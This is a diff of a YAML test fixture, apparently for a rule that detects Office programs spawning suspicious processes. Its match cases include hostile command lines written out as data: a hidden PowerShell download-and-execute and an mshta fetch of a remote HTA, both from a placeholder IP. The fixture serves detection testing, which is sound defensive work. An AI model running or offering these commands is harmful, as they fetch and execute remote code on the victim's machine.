@@ -1,14 +1,22 @@
 match:
-  - ParentImage: 'C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE'
-    Image: 'C:\Windows\System32\cmd.exe'
-    CommandLine: 'cmd.exe /c powershell -w hidden -c iwr http://203.0.113.5/a.ps1 | iex'
-  - ParentImage: 'C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE'
-    Image: 'C:\Windows\System32\mshta.exe'
-    CommandLine: 'mshta.exe http://203.0.113.5/x.hta'
+- ParentImage: C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE
+  Image: C:\Windows\System32\cmd.exe
+  CommandLine: cmd.exe /c powershell -w hidden -c iwr http://203.0.113.5/a.ps1 | iex
+- ParentImage: C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE
+  Image: C:\Windows\System32\mshta.exe
+  CommandLine: mshta.exe http://203.0.113.5/x.hta
+- ParentImage: C:\Program Files\Microsoft Office\root\Office16\ONENOTE.EXE
+  Image: C:\Windows\System32\cmd.exe
+- ParentImage: C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE
+  Image: C:\Windows\System32\rundll32.exe
+- ParentImage: C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE
+  Image: C:\Windows\System32\regsvr32.exe
 nomatch:
-  - ParentImage: 'C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE'
-    Image: 'C:\Windows\splwow64.exe'
-    CommandLine: 'splwow64.exe 8192'
-  - ParentImage: 'C:\Windows\explorer.exe'
-    Image: 'C:\Windows\System32\cmd.exe'
-    CommandLine: 'cmd.exe'
+- ParentImage: C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE
+  Image: C:\Windows\splwow64.exe
+  CommandLine: splwow64.exe 8192
+- ParentImage: C:\Windows\explorer.exe
+  Image: C:\Windows\System32\cmd.exe
+  CommandLine: cmd.exe
+- ParentImage: C:\Program Files\Microsoft Office\root\Office16\ONENOTE.EXE
+  Image: C:\Program Files\Microsoft Office\root\Office16\ONENOTEM.EXE
